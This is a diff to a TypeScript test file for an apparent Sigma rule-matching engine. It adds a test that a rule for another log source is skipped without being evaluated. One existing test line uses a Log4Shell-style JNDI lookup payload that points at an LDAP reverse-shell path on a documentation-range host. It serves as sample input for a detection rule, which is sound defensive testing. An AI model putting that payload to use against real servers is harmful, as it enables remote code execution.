@@ -65,6 +65,22 @@ describe('a mapping adds and never removes a match', () => {
     expect(mappedLog(createResolver([map('nginx', { category: 'webserver' })], [], NOW), entry)).toBeUndefined();
   });
 
+  it('a rule for another source costs an unmapped log nothing but the comparison', () => {
+    const resolver = createResolver([map('nginx', { category: 'webserver' })], [], NOW);
+    const read = vi.spyOn(SigmaDetectionEngine, 'flatten');
+    const untouched = rule({ product: 'windows', category: 'process_creation' }, {});
+    Object.defineProperty(untouched, 'detection', { get: () => { throw new Error('evaluated'); } });
+    const errors: string[] = [];
+    const entry = log('billing');
+    expect(SigmaDetectionEngine.matchRule(untouched, entry, undefined, (_id, m) => errors.push(m), mappedLog(resolver, entry))).toBeNull();
+    expect(errors).toEqual([]);
+    expect(read).not.toHaveBeenCalled();
+    // One that does apply is evaluated.
+    Object.defineProperty(untouched, 'logsource', { value: { service: 'billing' } });
+    SigmaDetectionEngine.matchRule(untouched, entry, undefined, (_id, m) => errors.push(m), mappedLog(resolver, entry));
+    expect(errors).toEqual(['evaluated']);
+  });
+
   it('matches wildcard patterns without caring about capitals', () => {
     const entry = log('Nginx-edge', {}, 'GET /x ${jndi:ldap://203.0.113.9/Basic/ReverseShell/x}');
     expect(run(sigmahq('web_jndi_exploit'), entry, [map('nginx*', { category: 'webserver' })])).not.toBeNull();
